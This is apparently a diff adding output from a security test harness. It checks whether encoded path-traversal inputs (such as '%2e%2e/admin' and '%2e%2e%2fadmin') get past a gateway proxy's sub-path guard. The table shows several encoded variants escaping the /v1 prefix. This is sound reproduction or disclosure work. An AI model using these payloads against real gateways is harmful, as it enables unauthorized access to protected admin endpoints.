@@ -1,0 +1,14 @@
+2026-12-15 00:40:52,637,p213251,{hop_app.py:371},WARNING,generic_proxy: illegal sub-path '../admin'
+target repo: /home/teycir/Repos/mcp-gateway-registry
+harness:     /tmp/mcp-gw-guardcheck-o07fkcj6
+case               entity_path suffix                       outbound path                                 escape?
+baseline           reports                                  /v1/reports                                   False (host-ok)
+literal-dot        ../admin                                 <HTTPException: 400: Illegal sub-path>        False (REJECTED)
+encoded-dot        %2e%2e/admin                             /v1/%2e%2e/admin                              True (host-ok)
+mixed-encoded-dot  %2E%2E/admin                             /v1/%2E%2E/admin                              True (host-ok)
+double-encoded-dot %252e%252e/admin                         /v1/%252e%252e/admin                          False (host-ok)
+encoded-slash      %2e%2e%2fadmin                           /v1/%2e%2e%2fadmin                            True (host-ok)
+backslash          %2e%2e%5cadmin                           /v1/%2e%2e%5cadmin                            False (host-ok)
+multi-traversal    %2e%2e%2f%2e%2e%2fadmin                  /v1/%2e%2e%2f%2e%2e%2fadmin                   True (host-ok)
+
+[+] unit-level reproduction: encoded-dot, mixed-case and encoded-slash entity paths escape /v1 while the host pin still passes.
